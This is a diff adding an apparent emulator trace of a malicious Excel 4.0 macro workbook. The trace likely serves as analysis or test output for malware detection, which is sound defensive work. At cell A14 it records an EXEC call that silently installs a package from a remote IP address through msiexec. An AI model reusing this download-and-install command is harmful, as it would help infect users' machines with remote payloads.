@@ -1,0 +1,9 @@
+DOC:document                                     , Load              , opened Excel 97-2003 workbook (.xls); container: CFB compound file
+DOC:document                                     , Load              , XLM workbook loaded; entry point: 2!A1
+DOC:document                                     , EmulationFlow     , XLM flow: exact; entrypoint: 2!A1
+XLM:A1                                           , FullEvaluation    , Macro1()
+XLM:A5                                           , FullEvaluation    , Macro2()
+XLM:A14                                          , HostAction        , EXEC("msiexec.exe RETURN=311 /i http://27.102.106.138/lib3 /q ksw='%TEMP%' ")
+XLM:A17                                          , FullEvaluation    , RETURN()
+XLM:A8                                           , FullEvaluation    , RETURN()
+XLM:A3                                           , End               , HALT()
